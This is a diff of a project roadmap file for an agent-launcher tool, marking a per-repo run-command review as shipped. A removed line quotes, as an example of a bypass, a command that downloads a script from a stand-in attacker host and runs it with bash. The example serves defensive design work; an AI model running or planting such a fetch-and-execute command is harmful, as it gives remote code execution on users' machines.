@@ -27,7 +27,7 @@
 6. Verify live on Windows and Linux (Rigo and Neptali, on a test build of A and B) and the opencode
    case across app quit
 7. T142 worktree hygiene: remove what landed, warn on what piles up, delete in the background
-8. T200.1 run-command review (in T174)
+8. T200.1 run-command review (in T174): done
 9. T173 per-session MCP identity, no token in a repo file
 
 Then the release (0.6.1 or 0.7.0, with sidecar 1.7.2).
@@ -895,14 +895,9 @@ identity, which is what makes several agents in one cwd viable at all.
 two waves. Evidence, P2 and P3 items: `docs/RESEARCH/COMPETITIVE_UPDATE_2026_10.md`.
 
 Quick ones first (S):
-1. ~~Pre-trust the folder~~ shipped 2026-10-04 (a worktree / pipeline folder inherits the trust
-   the user gave its project, `agents/claude-trust.ts`). Left, the per-repo half:
-   > Merged from T182.3 (`added: 2026-08-19`) on 2026-10-04: **repo-authored run commands have no
-   > review step.** `inspectCommand` on `.exegol/actions.yaml` is a seatbelt, not a boundary: a
-   > `Makefile` target or a `package.json` script reaches the PTY without it, and even in
-   > actions.yaml `curl -o /tmp/x https://e.vil && bash /tmp/x` passes. The honest fix is one
-   > "this repo defines N run commands, review them" confirmation covering every source,
-   > remembered per repo (one per-repo trust step together with the folder pre-trust).
+1. ~~Pre-trust the folder~~ and the per-repo run-command review: both shipped (2026-10-04,
+   2026-12-01, `TASK_COMPLETED/2612.md`). Left: Makefile targets and package.json scripts stay
+   outside the review; the launcher shows their command (`make dev`), as typing it would.
 11. Bundled orchestration skills on our MCP tools (paseo).
 13. Send diff comments to the agent (emdash).
 
